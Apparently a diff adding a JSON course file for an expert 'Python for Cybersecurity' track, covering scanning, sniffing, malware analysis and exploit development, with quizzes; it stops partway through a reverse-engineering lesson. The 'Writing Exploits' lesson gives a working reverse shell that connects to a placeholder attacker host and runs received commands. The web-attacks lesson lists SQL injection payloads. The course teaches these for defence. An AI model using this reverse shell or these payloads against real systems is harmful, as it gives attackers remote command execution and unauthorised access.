@@ -1,0 +1,329 @@
+[
+  {
+    "id": "python_cybersecurity_expert",
+    "title": "Python for Cybersecurity",
+    "path": "Python",
+    "level": "Expert",
+    "modules": [
+      {
+        "id": "m_1",
+        "title": "Python for Networking and Cybersecurity",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Socket Programming",
+            "summary": "A socket is an endpoint for sending or receiving data across a network. Sockets allow Python programs to communicate over TCP/IP or UDP protocols.\n\nKey Terms:\n\nIP Address: Identifies a device on a network\n\nPort: Identifies a specific application/service on a device\n\nTCP (Transmission Control Protocol): Reliable, connection-oriented\n\nUDP (User Datagram Protocol): Fast, connectionless\n\nExample: TCP Client-Server\n\nServer:\n\nimport socket\n\nserver = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\nserver.bind(('127.0.0.1', 5000))\nserver.listen(1)\nprint(\"Server listening...\")\n\nconn, addr = server.accept()\nprint(f\"Connected by {addr}\")\ndata = conn.recv(1024)\nprint(\"Received:\", data.decode())\nconn.sendall(\"Hello Client!\".encode())\nconn.close()\n\nClient:\n\nimport socket\n\nclient = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\nclient.connect(('127.0.0.1', 5000))\nclient.sendall(\"Hello Server!\".encode())\nresponse = client.recv(1024)\nprint(\"Server says:\", response.decode())\nclient.close()\n\nKey Points:\n\nSockets enable network communication programmatically\n\nTCP ensures data reliability, UDP ensures speed\n\nEach connection needs IP + Port\n\nPython's socket module is the core for building networking tools",
+            "resources": [],
+            "quiz": [
+              {"question": "What is a socket?", "options": ["A type of file", "An endpoint for network communication", "A database connection", "A web browser"], "answer": "An endpoint for network communication"},
+              {"question": "TCP stands for:", "options": ["Total Control Protocol", "Transmission Control Protocol", "Transport Connection Protocol", "Text Communication Protocol"], "answer": "Transmission Control Protocol"}
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Network Scanning with Python",
+            "summary": "Network scanning is used to discover hosts, open ports, and services—a fundamental cybersecurity skill.\n\nKey Terms:\n\nPing sweep: Checks which hosts are alive\n\nPort scanning: Identifies open ports and services\n\nFirewall: May block certain scans\n\nSocket timeout: Stops waiting for unresponsive hosts\n\nExample: Simple Port Scanner\n\nimport socket\n\ntarget = \"127.0.0.1\"\nports = [22, 80, 443, 5000]\n\nfor port in ports:\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.settimeout(1)\n    result = s.connect_ex((target, port))\n    if result == 0:\n        print(f\"Port {port} is open\")\n    else:\n        print(f\"Port {port} is closed\")\n    s.close()\n\nKey Points:\n\nUse socket.connect_ex to check ports\n\nTimeouts prevent program from hanging\n\nScanning can be used for security auditing or detecting vulnerabilities",
+            "resources": [],
+            "quiz": [
+              {"question": "Port scanning is used to:", "options": ["Close ports", "Identify open ports and services", "Encrypt traffic", "Create websites"], "answer": "Identify open ports and services"},
+              {"question": "connect_ex returns 0 when:", "options": ["Port is closed", "Port is open", "Error occurs", "Timeout happens"], "answer": "Port is open"}
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Packet Handling with Python",
+            "summary": "Packet handling lets Python read network packets and extract information. Libraries like scapy are used.\n\nKey Terms:\n\nPacket: Small unit of network data\n\nHeader: Contains metadata (IP, port, protocol)\n\nPayload: Actual data being transmitted\n\nSniffing: Capturing packets for analysis\n\nExample: Sniffing HTTP Packets\n\nfrom scapy.all import sniff\n\ndef packet_callback(packet):\n    if packet.haslayer('TCP'):\n        print(packet.summary())\n\nsniff(filter=\"tcp port 80\", prn=packet_callback, count=5)\n\nKey Points:\n\nScapy allows sending, sniffing, and analyzing packets\n\nPackets include headers and payloads\n\nCan be used to debug networks, test security, or simulate attacks\n\nAlways practice legally in controlled environments",
+            "resources": [],
+            "quiz": [
+              {"question": "Packet sniffing is:", "options": ["Sending packets", "Capturing packets for analysis", "Blocking packets", "Encrypting packets"], "answer": "Capturing packets for analysis"},
+              {"question": "Scapy is used for:", "options": ["Web development", "Packet handling and analysis", "Database management", "File processing"], "answer": "Packet handling and analysis"}
+            ]
+          },
+          {
+            "id": "lesson_4",
+            "title": "Automating Network Tasks",
+            "summary": "Python can automate network administration and cybersecurity tasks, such as:\n\nChecking host availability\n\nScanning ports\n\nMonitoring logs\n\nExtracting data from traffic\n\nExample: Ping Sweep Automation\n\nimport subprocess\nimport platform\n\nhosts = [\"127.0.0.1\", \"192.168.1.1\"]\n\nfor host in hosts:\n    param = \"-n\" if platform.system().lower()==\"windows\" else \"-c\"\n    command = [\"ping\", param, \"1\", host]\n    response = subprocess.run(command, stdout=subprocess.PIPE)\n    if response.returncode == 0:\n        print(f\"{host} is online\")\n    else:\n        print(f\"{host} is offline\")\n\nKey Points:\n\nAutomates repetitive tasks saving time and effort\n\nCross-platform considerations: Windows vs Linux\n\nScripts can monitor networks or detect anomalies",
+            "resources": [],
+            "quiz": [
+              {"question": "subprocess module is used for:", "options": ["GUI creation", "Running system commands", "Web scraping", "Data analysis"], "answer": "Running system commands"},
+              {"question": "Ping sweep checks:", "options": ["Port status", "Host availability", "File integrity", "Password strength"], "answer": "Host availability"}
+            ]
+          },
+          {
+            "id": "lesson_5",
+            "title": "Building a Mini Security Tool",
+            "summary": "Combine sockets, loops, and logging for a small cybersecurity tool:\n\nimport socket\nimport logging\n\nlogging.basicConfig(filename=\"scan.log\", level=logging.INFO)\ntarget = \"127.0.0.1\"\nports = range(20, 1025)\n\nfor port in ports:\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.settimeout(0.5)\n    result = s.connect_ex((target, port))\n    if result == 0:\n        print(f\"Port {port} is open\")\n        logging.info(f\"Port {port} open\")\n    s.close()\n\nLearnings:\n\nCombines networking, loops, conditionals, and logging\n\nRealistic tool for security assessment\n\nEncourages structured and maintainable code\n\nKey Points:\n\nPython enables prototyping security tools quickly\n\nUse logging to record scan results\n\nAlways respect legal boundaries when scanning networks",
+            "resources": [],
+            "quiz": [
+              {"question": "logging module is used for:", "options": ["User input", "Recording events and errors", "Graphics", "Network connections"], "answer": "Recording events and errors"},
+              {"question": "Security tools should:", "options": ["Run without permission", "Respect legal boundaries", "Delete system files", "Crash networks"], "answer": "Respect legal boundaries"}
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_2",
+        "title": "Advanced Cybersecurity Python Projects",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Automated Port and Vulnerability Scanner",
+            "summary": "An automated vulnerability scanner is a script that identifies open ports and weak points in a system. This combines networking, sockets, and basic security principles.\n\nKey Terms:\n\nPort scanning: Finding open ports to identify services\n\nVulnerability: Weakness in software or system\n\nEnumeration: Collecting information about hosts and services\n\nException handling: Prevents script from crashing\n\nExample: Python Automated Port Scanner\n\nimport socket\nfrom datetime import datetime\n\ntarget = \"127.0.0.1\"\nports = range(20, 1025)\n\nprint(f\"Scanning {target} from {datetime.now()}\")\nfor port in ports:\n    try:\n        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n        s.settimeout(0.5)\n        if s.connect_ex((target, port)) == 0:\n            print(f\"[+] Port {port} is open\")\n        s.close()\n    except Exception as e:\n        print(f\"Error on port {port}: {e}\")\n\nAdvanced Concept:\n\nIntegrate multi-threading to scan multiple ports simultaneously for speed\n\nUse logging to save results for later analysis\n\nKey Points:\n\nScanning is ethical only in controlled or authorized environments\n\nHelps in penetration testing by finding open services\n\nPython allows you to automate repetitive cybersecurity tasks efficiently",
+            "resources": [],
+            "quiz": [
+              {"question": "Vulnerability scanning identifies:", "options": ["Strong passwords", "Weak points in a system", "Fast networks", "Safe websites"], "answer": "Weak points in a system"},
+              {"question": "Multi-threading in scanning helps:", "options": ["Reduce speed", "Scan multiple ports simultaneously", "Increase errors", "Close ports"], "answer": "Scan multiple ports simultaneously"}
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Brute Force Script (Ethical Use)",
+            "summary": "A brute force attack attempts every possible password to access a system. For learning, we create a controlled simulation against a local test server.\n\nKey Terms:\n\nBrute force: Trying all combinations\n\nHashing: Converting passwords to fixed-length encrypted values\n\nRate limiting: Prevents too many login attempts\n\nEthical hacking: Practicing legally in controlled setups\n\nExample: Simple Brute Force Simulation\n\npassword = \"cyber123\"\nguess_list = [\"1234\", \"password\", \"cyber123\", \"admin\"]\n\nfor attempt in guess_list:\n    if attempt == password:\n        print(f\"Password found: {attempt}\")\n        break\n    else:\n        print(f\"Tried: {attempt} - Failed\")\n\nAdvanced Concept:\n\nCombine Python with hashing libraries to crack hashed passwords\n\nAdd multi-threading and logging for efficiency and record-keeping\n\nKey Points:\n\nAlways test on your own lab or virtual machines\n\nBrute forcing demonstrates password strength importance\n\nPython scripting enables rapid experimentation with security concepts",
+            "resources": [],
+            "quiz": [
+              {"question": "Brute force attacks try:", "options": ["Single password", "All possible combinations", "No passwords", "Random usernames"], "answer": "All possible combinations"},
+              {"question": "Ethical hacking requires:", "options": ["Permission and controlled environments", "No restrictions", "Public systems", "Paid tools only"], "answer": "Permission and controlled environments"}
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Network Traffic Analyzer",
+            "summary": "A network analyzer inspects live network traffic, helping detect anomalies, attacks, or misconfigurations. Python's Scapy library is essential.\n\nKey Terms:\n\nPacket sniffing: Capturing packets on a network\n\nProtocol: Rules defining communication (TCP, UDP, HTTP, DNS)\n\nPayload: The actual data being transmitted\n\nFilters: Select only relevant traffic\n\nExample: Monitor HTTP Traffic\n\nfrom scapy.all import sniff\n\ndef analyze_packet(packet):\n    if packet.haslayer('TCP') and packet['TCP'].dport == 80:\n        print(packet.summary())\n        if packet.haslayer('Raw'):\n            print(packet['Raw'].load)\n\nsniff(filter=\"tcp port 80\", prn=analyze_packet, count=10)\n\nAdvanced Concept:\n\nDetect suspicious traffic patterns\n\nLog traffic for offline analysis\n\nCan be extended for intrusion detection system simulation\n\nKey Points:\n\nPython enables real-time network analysis\n\nUnderstanding protocol layers helps in detecting attacks\n\nCan integrate with machine learning for anomaly detection",
+            "resources": [],
+            "quiz": [
+              {"question": "Network analyzer helps detect:", "options": ["Good websites", "Anomalies and attacks", "Fast downloads", "Safe passwords"], "answer": "Anomalies and attacks"},
+              {"question": "Payload refers to:", "options": ["Packet header", "Actual data transmitted", "IP address", "Port number"], "answer": "Actual data transmitted"}
+            ]
+          },
+          {
+            "id": "lesson_4",
+            "title": "Automated Security Alerts",
+            "summary": "Automate detection and notification of suspicious network events.\n\nKey Terms:\n\nAlert system: Notifies admin of issues\n\nEvent logging: Records system or network activity\n\nThreshold: Trigger alert when certain conditions are met\n\nExample: Port Scan Detection Alert\n\nimport socket\nimport smtplib\n\ntarget = \"127.0.0.1\"\nports_to_monitor = [22, 80, 443]\n\nfor port in ports_to_monitor:\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.settimeout(0.5)\n    if s.connect_ex((target, port)) == 0:\n        print(f\"[ALERT] Port {port} is open\")\n    s.close()\n\nAdvanced Concept:\n\nCombine with logging and database storage for full monitoring\n\nReal-world security teams use Python for SIEM tools (Security Information and Event Management)\n\nKey Points:\n\nAutomates network security monitoring\n\nPython can interface with email, Slack, or SMS APIs for alerts\n\nEnhances incident response capabilities",
+            "resources": [],
+            "quiz": [
+              {"question": "SIEM stands for:", "options": ["Security Information and Event Management", "System Integration and Event Monitoring", "Secure Internet Email Manager", "Security Intrusion Elimination Method"], "answer": "Security Information and Event Management"},
+              {"question": "Automated alerts help with:", "options": ["Incident response", "Deleting files", "Slowing networks", "Creating viruses"], "answer": "Incident response"}
+            ]
+          },
+          {
+            "id": "lesson_5",
+            "title": "Penetration Testing Script",
+            "summary": "Build a script that combines scanning, enumeration, and reporting for penetration testing.\n\nSteps:\n\nScan target ports\n\nIdentify running services\n\nRecord vulnerabilities or open ports\n\nGenerate a report\n\nExample Skeleton Script\n\nimport socket\nimport logging\n\nlogging.basicConfig(filename=\"pentest_report.log\", level=logging.INFO)\ntarget = \"127.0.0.1\"\nports = range(20, 1025)\n\nfor port in ports:\n    try:\n        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n        s.settimeout(0.5)\n        if s.connect_ex((target, port)) == 0:\n            print(f\"Port {port} is open\")\n            logging.info(f\"Port {port} open\")\n        s.close()\n    except Exception as e:\n        logging.error(f\"Error on port {port}: {e}\")\n\nAdvanced Concept:\n\nCombine Scapy, Nmap (via Python), and logging for full automation\n\nCan be extended to vulnerability scanning and report generation\n\nKey Points:\n\nPython is perfect for ethical hacking labs\n\nAutomates repetitive tasks in penetration testing\n\nEncourages safe, structured, and reproducible testing",
+            "resources": [],
+            "quiz": [
+              {"question": "Penetration testing scripts help:", "options": ["Automate scanning and reporting", "Delete data", "Crash systems", "Hide malware"], "answer": "Automate scanning and reporting"},
+              {"question": "Reporting in pentesting is:", "options": ["Optional", "Essential for documentation", "Illegal", "Unethical"], "answer": "Essential for documentation"}
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_3",
+        "title": "Malware Analysis and Threat Hunting",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Malware Analysis Basics",
+            "summary": "Malware is malicious software designed to harm, infiltrate, or exploit systems. Malware analysis is understanding how malware works to prevent and mitigate attacks.\n\nKey Terms:\n\nMalware: Any malicious software (virus, trojan, ransomware, spyware)\n\nStatic Analysis: Examining code without executing it\n\nDynamic Analysis: Running malware in a controlled environment\n\nSandbox: Isolated environment to safely test malware\n\nHashing: Calculating unique identifiers for files to detect changes\n\nExample:\n\nYou have a suspicious .exe file\n\nStatic analysis: Check its hash, strings, headers\n\nDynamic analysis: Run in a virtual machine to see its behavior\n\nPython Tools:\n\nhashlib -> compute file hashes\n\npefile -> inspect Windows executable structure\n\nyara-python -> pattern matching for malware\n\nKey Points:\n\nMalware analysis prevents attacks and strengthens defenses\n\nPython can automate hash checks, string extraction, and reports\n\nAlways use sandboxed labs for dynamic analysis",
+            "resources": [],
+            "quiz": [
+              {"question": "Malware is:", "options": ["Helpful software", "Malicious software", "Operating system", "Antivirus program"], "answer": "Malicious software"},
+              {"question": "Static analysis means:", "options": ["Running the malware", "Examining code without executing", "Deleting files", "Network scanning"], "answer": "Examining code without executing"}
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "File Hashing and Integrity Checks",
+            "summary": "Hashes identify files uniquely. Comparing hashes helps detect malware or tampered files.\n\nKey Terms:\n\nMD5, SHA-1, SHA-256: Cryptographic hash functions\n\nFile Integrity: Ensuring a file hasn't been altered\n\nChecksum: The resulting hash value\n\nExample: Python Script for SHA-256\n\nimport hashlib\n\nfile_path = \"suspicious_file.exe\"\n\nwith open(file_path, \"rb\") as f:\n    file_data = f.read()\n    sha256_hash = hashlib.sha256(file_data).hexdigest()\n\nprint(f\"SHA-256: {sha256_hash}\")\n\nAdvanced Concept:\n\nCompare hash against known malware databases\n\nAutomate for batch scanning multiple files\n\nDetect file modifications in real time using Python\n\nKey Points:\n\nHashes are digital fingerprints\n\nPython can monitor filesystems to detect changes\n\nEssential for incident response and threat hunting",
+            "resources": [],
+            "quiz": [
+              {"question": "SHA-256 is a:", "options": ["Programming language", "Hash function", "Database", "Network protocol"], "answer": "Hash function"},
+              {"question": "File hashing helps detect:", "options": ["File size", "File modifications", "File names", "File locations"], "answer": "File modifications"}
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Extracting Indicators of Compromise (IoCs)",
+            "summary": "IoCs (Indicators of Compromise) are clues that a system has been attacked. Python scripts can extract and monitor IoCs like IPs, domains, or hashes.\n\nKey Terms:\n\nIoC: Observable evidence of intrusion\n\nYARA Rules: Pattern matching to detect malware families\n\nRegular Expressions: Extract patterns from files or logs\n\nExample: Extract IPs from logs\n\nimport re\n\nlog_data = open(\"network_log.txt\").read()\nip_pattern = r\"\\b(?:[0-9]{1,3}\\.){3}[0-9]{1,3}\\b\"\nips = re.findall(ip_pattern, log_data)\n\nprint(\"Suspicious IPs found:\", ips)\n\nAdvanced Concept:\n\nAutomate log scanning across multiple servers\n\nIntegrate with threat intelligence APIs\n\nBuild alert systems for suspicious IoCs\n\nKey Points:\n\nIoCs help identify attacks early\n\nPython makes it possible to extract and analyze data at scale\n\nRegular expressions are critical for pattern detection",
+            "resources": [],
+            "quiz": [
+              {"question": "IoC stands for:", "options": ["Input Output Control", "Indicator of Compromise", "Internet of Computers", "Internal Operating Code"], "answer": "Indicator of Compromise"},
+              {"question": "Regular expressions are used for:", "options": ["Pattern matching", "Math operations", "File deletion", "Network setup"], "answer": "Pattern matching"}
+            ]
+          },
+          {
+            "id": "lesson_4",
+            "title": "Dynamic Malware Analysis (Sandbox Automation)",
+            "summary": "Dynamic analysis observes malware behavior at runtime. Python can automate sandbox interactions to collect behavioral data.\n\nKey Terms:\n\nVirtual Machine: Isolated environment for safe execution\n\nAPI Hooking: Capturing system calls made by malware\n\nBehavioral Indicators: File creation, registry changes, network requests\n\nExample: Automating a Sandbox Log\n\nimport os\nimport shutil\n\nsandbox_dir = \"C:/sandbox/\"\nmalware_file = \"sample.exe\"\nlog_file = \"behavior_log.txt\"\n\n# Copy malware to sandbox\nshutil.copy(malware_file, sandbox_dir)\n\n# Simulate monitoring\nwith open(log_file, \"w\") as log:\n    log.write(\"Malware executed\\n\")\n    log.write(\"Created file: C:/sandbox/malicious.txt\\n\")\n    log.write(\"Connected to IP: 192.168.1.100\\n\")\n\nprint(\"Sandbox log saved.\")\n\nAdvanced Concept:\n\nCombine with Python libraries like psutil to monitor processes\n\nCapture network activity with Scapy or sockets\n\nAutomate multi-sample testing in controlled labs\n\nKey Points:\n\nAlways perform dynamic analysis in isolated sandboxes\n\nPython can collect process, file, and network behaviors\n\nHelps understand malware capabilities safely",
+            "resources": [],
+            "quiz": [
+              {"question": "Sandbox is used for:", "options": ["Safe malware execution", "Data backup", "Web hosting", "Email storage"], "answer": "Safe malware execution"},
+              {"question": "psutil library monitors:", "options": ["Processes and system resources", "Networks only", "Files only", "Emails"], "answer": "Processes and system resources"}
+            ]
+          },
+          {
+            "id": "lesson_5",
+            "title": "Threat Hunting Automation",
+            "summary": "Threat hunting is the process of searching for active attacks or hidden malware in systems. Python scripts can scan logs, monitor endpoints, and identify anomalies.\n\nKey Terms:\n\nAnomaly detection: Finding unusual patterns in system activity\n\nSIEM Integration: Feed scripts' outputs into Security Information and Event Management systems\n\nAutomation: Reduces time for human analysts\n\nExample: Detect unusual login times\n\nimport csv\nfrom datetime import datetime\n\nlog_file = \"login_activity.csv\"\n\nwith open(log_file) as f:\n    reader = csv.DictReader(f)\n    for row in reader:\n        login_time = datetime.strptime(row[\"timestamp\"], \"%Y-%m-%d %H:%M:%S\")\n        if login_time.hour < 6 or login_time.hour > 22:\n            print(f\"Suspicious login: {row['user']} at {row['timestamp']}\")\n\nAdvanced Concept:\n\nIntegrate with SIEM or ElasticSearch\n\nCombine network traffic, file monitoring, and endpoint logs\n\nPython can trigger automated alerts for suspected attacks\n\nKey Points:\n\nThreat hunting is proactive cybersecurity\n\nPython scripts enhance speed, accuracy, and automation\n\nCan simulate real-world enterprise threat detection",
+            "resources": [],
+            "quiz": [
+              {"question": "Threat hunting is:", "options": ["Reactive security", "Proactive cybersecurity", "Data deletion", "System backup"], "answer": "Proactive cybersecurity"},
+              {"question": "Anomaly detection finds:", "options": ["Normal patterns", "Unusual patterns", "Fast networks", "Safe files"], "answer": "Unusual patterns"}
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_4",
+        "title": "Advanced Penetration Testing and Exploit Development",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Introduction to Penetration Testing with Python",
+            "summary": "Penetration Testing (or Pentesting) is the practice of testing computer systems, networks, or web applications to find vulnerabilities that attackers could exploit. Pentesters simulate real attacks ethically to strengthen security.\n\nPython is widely used in pentesting because it is flexible, easy to read, and has many libraries for network scanning, automation, and exploit development.\n\nKey Terms:\n\nVulnerability: A weakness in a system that could be exploited.\n\nExploit: A program or script that takes advantage of a vulnerability.\n\nPayload: The part of an exploit that executes a specific action, like opening a reverse shell.\n\nEthical Hacking: Performing hacking activities legally, with permission.\n\nPython Tools Commonly Used in Pentesting:\n\nScapy: For crafting and sending custom network packets.\n\nRequests: For web application testing.\n\nSocket: For low-level network interactions.\n\nParamiko: Automates SSH connections.\n\nImpacket: Manipulates network protocols like SMB, MSRPC.",
+            "resources": [],
+            "quiz": [
+              {"question": "What is the main goal of penetration testing?", "options": ["Break systems for fun", "Find vulnerabilities to improve security", "Delete data", "Encrypt files"], "answer": "Find vulnerabilities to improve security"},
+              {"question": "Python is useful in pentesting because:", "options": ["It is slow but secure", "It is flexible, readable, and has many libraries", "Only runs on Windows", "Requires no programming knowledge"], "answer": "It is flexible, readable, and has many libraries"}
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Network Scanning with Python",
+            "summary": "Network scanning is the process of discovering active devices, open ports, and running services on a network. This is the first step in pentesting. Python allows automated scanning, reporting, and analysis.\n\nTechniques:\n\nPing Sweep: Identify live hosts using ICMP requests.\n\nPort Scanning: Check which ports are open on a device (like 22 for SSH, 80 for HTTP).\n\nService Detection: Determine the type of service running on open ports.\n\nPython Example: Using socket for a simple TCP port scanner:\n\nimport socket\n\ntarget_ip = '192.168.1.10'\nports = [22, 80, 443]\n\nfor port in ports:\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.settimeout(1)\n    result = s.connect_ex((target_ip, port))\n    if result == 0:\n        print(f\"Port {port} is open\")\n    s.close()\n\nImportant Notes:\n\nAlways have explicit permission to scan networks. Unauthorized scanning is illegal.\n\nCombine multiple scans to map out network topology and services.\n\nKey Terms:\n\nTCP Connect Scan: Attempts full connection to a port.\n\nSYN Scan: Sends SYN packet to detect if port is open without completing handshake.\n\nStealth Scan: Avoids detection by firewalls or IDS.",
+            "resources": [],
+            "quiz": [
+              {"question": "What Python module is commonly used for low-level network scanning?", "options": ["Requests", "Socket", "Pandas", "Flask"], "answer": "Socket"},
+              {"question": "Ping sweep is used to:", "options": ["Scan websites", "Identify live hosts", "Encrypt traffic", "Launch exploits"], "answer": "Identify live hosts"}
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Writing Exploits in Python",
+            "summary": "Exploits are scripts that target vulnerabilities to gain unauthorized access. Writing them in Python allows customization and integration with pentesting workflows.\n\nExploit Development Steps:\n\nIdentify Vulnerability: Know what weakness you're targeting.\n\nCraft Payload: Decide what the exploit should do (e.g., reverse shell, file read).\n\nDevelop Script: Use Python libraries like socket, os, or subprocess.\n\nTest Safely: Use virtual machines or lab environments to avoid damaging real systems.\n\nExample: Reverse shell skeleton in Python:\n\nimport socket\nimport subprocess\n\ns = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\ns.connect((\"attacker_ip\", 4444))\nwhile True:\n    command = s.recv(1024).decode()\n    if command.lower() == \"exit\":\n        break\n    output = subprocess.getoutput(command)\n    s.send(output.encode())\ns.close()\n\nImportant Points:\n\nReverse shell connects from victim -> attacker.\n\nTest only in isolated labs to prevent legal issues.\n\nLearning exploit development enhances defensive security skills.\n\nKey Terms:\n\nShell: Interface for executing commands.\n\nReverse Shell: Shell initiated from target machine to attacker.\n\nBuffer Overflow: Sending more data than a program expects to overwrite memory.",
+            "resources": [],
+            "quiz": [
+              {"question": "Reverse shells are used to:", "options": ["Scan ports", "Gain remote command execution", "Encrypt data", "Capture screenshots"], "answer": "Gain remote command execution"},
+              {"question": "Python subprocess.getoutput() is used to:", "options": ["Send files", "Execute system commands", "Detect vulnerabilities", "Scan network"], "answer": "Execute system commands"}
+            ]
+          },
+          {
+            "id": "lesson_4",
+            "title": "Web Application Attacks with Python",
+            "summary": "Web apps are common targets. Python helps automate attacks like SQL injection, XSS, CSRF testing, and authentication bypass.\n\nPython Libraries for Web Pentesting:\n\nRequests: Send HTTP requests easily.\n\nBeautifulSoup / lxml: Parse HTML responses.\n\nSelenium: Automate browser interaction for testing.\n\nMechanize: Browser emulation for automated testing.\n\nExample: SQL Injection test with Python requests:\n\nimport requests\n\nurl = \"http://example.com/login\"\npayloads = [\"' OR '1'='1\", \"' OR 'a'='a\"]\n\nfor payload in payloads:\n    data = {\"username\": payload, \"password\": \"password\"}\n    response = requests.post(url, data=data)\n    if \"Welcome\" in response.text:\n        print(f\"Vulnerable with payload: {payload}\")\n\nKey Concepts:\n\nSQL Injection: Insert malicious SQL to manipulate database.\n\nXSS (Cross-Site Scripting): Inject scripts into web pages to attack users.\n\nCSRF (Cross-Site Request Forgery): Trick authenticated users into performing actions.\n\nSession Hijacking: Steal session cookies to impersonate users.",
+            "resources": [],
+            "quiz": [
+              {"question": "Which library is used to send HTTP requests in Python?", "options": ["Socket", "Requests", "Tkinter", "Numpy"], "answer": "Requests"},
+              {"question": "SQL Injection exploits:", "options": ["Python scripts", "Weak SQL queries", "Firewalls", "Network cables"], "answer": "Weak SQL queries"}
+            ]
+          },
+          {
+            "id": "lesson_5",
+            "title": "Automating Security Tasks with Python",
+            "summary": "Python can automate repetitive security tasks like scanning, monitoring, password attacks, or log analysis. Automation improves efficiency and consistency.\n\nExample Tasks:\n\nAutomated port scanning\n\nBrute-force login attempts (ethical, in lab)\n\nLog parsing for suspicious activity\n\nAlert generation for anomalies\n\nPython Example: Automate ping sweep:\n\nimport os\n\nnetwork = \"192.168.1.\"\nfor i in range(1, 255):\n    response = os.system(f\"ping -c 1 {network}{i}\")\n    if response == 0:\n        print(f\"{network}{i} is up\")\n\nKey Points:\n\nAutomation saves time in large environments.\n\nCombining Python scripts with cron jobs or CI/CD pipelines enhances security monitoring.\n\nEthical considerations are crucial: only automate with permission.\n\nKey Terms:\n\nAutomation: Making tasks run automatically without manual input.\n\nBrute Force: Trying multiple password combinations to gain access.\n\nLog Analysis: Reviewing system logs to detect anomalies.",
+            "resources": [],
+            "quiz": [
+              {"question": "Python automation in cybersecurity helps:", "options": ["Reduce workload and detect issues faster", "Delete files", "Break encryption", "Replace firewalls"], "answer": "Reduce workload and detect issues faster"},
+              {"question": "Ethical automation requires:", "options": ["Permission", "Random targets", "Exploiting websites", "None"], "answer": "Permission"}
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_5",
+        "title": "Malware Analysis and Reverse Engineering",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Introduction to Malware Analysis",
+            "summary": "Malware is software designed to damage, disrupt, or gain unauthorized access to a system. Malware analysis helps cybersecurity professionals understand how malware works, so they can detect, prevent, and mitigate it.\n\nTypes of Malware:\n\nVirus: Attaches to files, spreads when executed.\n\nWorm: Self-replicates across networks without user action.\n\nTrojan: Appears legitimate but contains malicious code.\n\nRansomware: Encrypts data and demands payment.\n\nSpyware: Monitors user activity secretly.\n\nPython in Malware Analysis:\nPython is used to analyze suspicious files, decode payloads, automate detection, and emulate malware behavior safely in controlled environments.\n\nKey Terms:\n\nStatic Analysis: Examining code or binaries without running them.\n\nDynamic Analysis: Running malware in a sandbox to observe behavior.\n\nSandbox: Safe, isolated environment for testing malware.\n\nExample: Reading a suspicious binary file in Python:\n\nwith open(\"malware_sample.exe\", \"rb\") as f:\n    data = f.read()\n    print(data[:100])  # Preview first 100 bytes",
+            "resources": [],
+            "quiz": [
+              {"question": "Malware is designed to:", "options": ["Protect systems", "Disrupt or gain unauthorized access", "Install Python", "Automate backups"], "answer": "Disrupt or gain unauthorized access"},
+              {"question": "A sandbox is:", "options": ["A testing environment", "Malware type", "Network port", "Encryption method"], "answer": "A testing environment"}
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Python for Static Analysis",
+            "summary": "Static analysis examines malware code or binary without executing it. Python can automate parsing of binaries, strings, headers, and file metadata.\n\nTools and Libraries:\n\npefile: Analyze Windows Portable Executable (PE) headers.\n\nyara-python: Pattern matching for malware detection.\n\nhashlib: Generate file hashes to detect known malware.\n\nExample: Checking file hashes:\n\nimport hashlib\n\nfile_path = \"malware_sample.exe\"\nwith open(file_path, \"rb\") as f:\n    file_data = f.read()\n    md5_hash = hashlib.md5(file_data).hexdigest()\n    print(f\"MD5: {md5_hash}\")\n\nKey Points:\n\nFile hashes help identify known malware.\n\nHeader analysis can reveal suspicious sections in binaries.\n\nString extraction can reveal hidden commands, URLs, or IPs used by malware.",
+            "resources": [],
+            "quiz": [
+              {"question": "Static analysis is done:", "options": ["By executing malware", "Without running malware", "On the network only", "Only for web apps"], "answer": "Without running malware"},
+              {"question": "Python library pefile is used for:", "options": ["Network scanning", "Inspecting PE headers", "Automating SSH", "Browser automation"], "answer": "Inspecting PE headers"}
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Python for Dynamic Analysis",
+            "summary": "Dynamic analysis runs malware in a controlled environment to monitor behavior. Python can automate interaction, capture network activity, and log system changes.\n\nTools and Libraries:\n\nsubprocess: Execute malware in sandbox safely.\n\npsutil: Monitor process creation, CPU, and memory usage.\n\nScapy: Capture network packets sent by malware.\n\npyshark: Analyze network traffic.\n\nExample: Monitor new processes during malware execution:\n\nimport psutil\nimport time\n\nbefore = psutil.pids()\n# Simulate malware execution\ntime.sleep(2)\nafter = psutil.pids()\nnew_processes = set(after) - set(before)\nprint(\"New processes:\", new_processes)\n\nKey Points:\n\nDynamic analysis reveals runtime behavior.\n\nCaptures network connections, file changes, and system calls.\n\nAlways use virtual machines to prevent infection.",
+            "resources": [],
+            "quiz": [
+              {"question": "Dynamic analysis involves:", "options": ["Running malware in a safe environment", "Reading file headers only", "Encrypting files", "Scanning websites"], "answer": "Running malware in a safe environment"},
+              {"question": "Python psutil is used to:", "options": ["Monitor processes", "Capture network traffic", "Generate hashes", "Scan ports"], "answer": "Monitor processes"}
+            ]
+          },
+          {
+            "id": "lesson_4",
+            "title": "Reverse Engineering Basics",
